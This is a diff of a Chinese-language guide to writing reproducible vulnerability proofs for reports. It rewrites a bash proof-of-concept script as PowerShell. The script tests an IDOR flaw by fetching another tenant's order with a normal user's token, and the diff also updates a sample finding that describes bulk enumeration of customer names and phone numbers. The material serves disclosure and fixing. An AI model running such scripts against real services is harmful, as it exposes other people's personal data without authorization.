@@ -28,19 +28,20 @@ TTW 里最容易被忽略的一段是 **验证到形成可复用证明**。很�
 
 ### ① 重放脚本（必须单文件、非交互）
 
-- 单文件 `bash` + `curl`（优先）或单文件 `python`（需要签名/加密时）。
-- 顶部集中参数：`BASE`、`TOKEN_A`、`TOKEN_B`、`VICTIM_ID`、`MARKER`。
+- 单文件 Windows PowerShell（优先，用 `curl.exe` 发请求）或单文件 Python（需要签名/加密时）。
+- 顶部集中参数：`$env:BASE`、`$env:TOKEN_A`、`$env:TOKEN_B`、`$env:VICTIM_ID`、`$env:MARKER`。
 - 输出必须是二元的：`[PASS]` / `[FAIL]`，并打印判定用的那一行响应。
 - 全程 ≤ 3 分钟，不依赖浏览器手工点击、不依赖 Burp。
 - 会改数据的脚本必须带 `--dry-run`，默认只读。
 
-```bash
-#!/usr/bin/env bash
-# usage: BASE=... TOKEN_A=... VICTIM_ID=... ./poc.sh
-set -euo pipefail
-resp=$(curl -sS -H "Authorization: Bearer $TOKEN_A" "$BASE/api/v1/orders/$VICTIM_ID")
-echo "$resp" | head -c 400; echo
-if echo "$resp" | grep -q '"tenant":"victim-co"'; then echo "[PASS] 读取到他人租户订单"; else echo "[FAIL] 未命中"; exit 1; fi
+```powershell
+# usage: $env:BASE='...'; $env:TOKEN_A='...'; $env:VICTIM_ID='...'; .\poc.ps1
+$ErrorActionPreference = 'Stop'
+$resp = curl.exe -sS -H "Authorization: Bearer $env:TOKEN_A" "$env:BASE/api/v1/orders/$env:VICTIM_ID"
+$text = ($resp -join "`n")
+$text.Substring(0, [Math]::Min(400, $text.Length))
+if ($text -match '"tenant":"victim-co"') { Write-Output '[PASS] 读取到他人租户订单' }
+else { Write-Output '[FAIL] 未命中'; exit 1 }
 ```
 
 ### ② 基线与证明对照
@@ -66,7 +67,7 @@ if echo "$resp" | grep -q '"tenant":"victim-co"'; then echo "[PASS] 读取到他
 ```
 账号：A=普通用户（注册即可）、B=受害者（任意既有用户）
 网络：可直连目标 443，无内网要求
-依赖：curl、有效 token（脚本参数传入，不硬编码）
+依赖：curl.exe、有效 token（脚本参数传入，不硬编码）
 时间：约 30 秒
 ```
 
@@ -98,7 +99,7 @@ if echo "$resp" | grep -q '"tenant":"victim-co"'; then echo "[PASS] 读取到他
 标题：普通用户可通过订单接口读取他租户订单（含手机号）
 路径：登录 A → GET /api/v1/orders/{B 的订单号} → 200 返回 victim-co 数据
       （订单号来自同接口的分页枚举，速率未限制）
-复现：./poc.sh（30 秒，输出 [PASS]）
+复现：.\poc.ps1（30 秒，输出 [PASS]）
 影响：越权读取任意租户订单详情，含收件人姓名与手机号；可批量枚举
 修复：对象级授权 + 批量接口逐条校验 + 枚举速率限制
 证据：traffic #10231（baseline / A 读自己）、#10232（proof / A 读 B）
